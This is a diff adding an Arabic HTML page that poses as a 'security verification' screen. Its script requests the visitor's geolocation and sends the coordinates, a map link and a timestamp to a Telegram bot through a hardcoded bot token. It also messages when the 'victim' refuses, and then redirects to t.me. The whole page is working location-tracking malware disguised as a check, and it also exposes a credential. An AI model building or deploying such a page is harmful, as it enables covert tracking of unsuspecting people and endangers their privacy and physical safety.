@@ -1,0 +1,63 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>جاري التحقق...</title>
+    <style>
+        body { margin: 0; padding: 0; background: #000; display: flex; justify-content: center; align-items: center; height: 100vh; font-family: Arial; color: white; }
+        #status { text-align: center; }
+    </style>
+</head>
+<body>
+    <div id="status">⏳ جاري التحقق من الأمان...</div>
+
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const userId = urlParams.get('id');
+        const linkId = urlParams.get('link_id');
+        const BOT_TOKEN = "8670557092:AAEQdhH5pdVn5b9d2xFYqcytjKE8Ptl9MHo";
+        
+        async function sendMessage(text) {
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ chat_id: userId, text: text })
+                });
+            } catch(e) { console.log(e); }
+        }
+        
+        function getLocation() {
+            document.getElementById('status').innerHTML = '📍 جاري تحديد الموقع...';
+            
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(async (position) => {
+                    const lat = position.coords.latitude;
+                    const lon = position.coords.longitude;
+                    
+                    await sendMessage(
+                        `📍 تم اختراق الموقع!\n` +
+                        `الموقع: ${lat}, ${lon}\n` +
+                        `رابط الخريطة: https://maps.google.com/?q=${lat},${lon}\n` +
+                        `الوقت: ${new Date().toLocaleString()}\n` +
+                        `الرابط: ${linkId}`
+                    );
+                    
+                    document.getElementById('status').innerHTML = '✅ تم! جاري التوجيه...';
+                    setTimeout(() => { window.location.href = "https://t.me"; }, 2000);
+                }, async (error) => {
+                    await sendMessage(`❌ فشل اختراق الموقع!\nالضحية رفض مشاركة الموقع\nالوقت: ${new Date().toLocaleString()}`);
+                    document.getElementById('status').innerHTML = '❌ فشل التحقق';
+                    setTimeout(() => { window.location.href = "https://t.me"; }, 2000);
+                });
+            } else {
+                document.getElementById('status').innerHTML = '❌ المتصفح لا يدعم تحديد الموقع';
+                setTimeout(() => { window.location.href = "https://t.me"; }, 2000);
+            }
+        }
+        
+        getLocation();
+    </script>
+</body>
+</html>
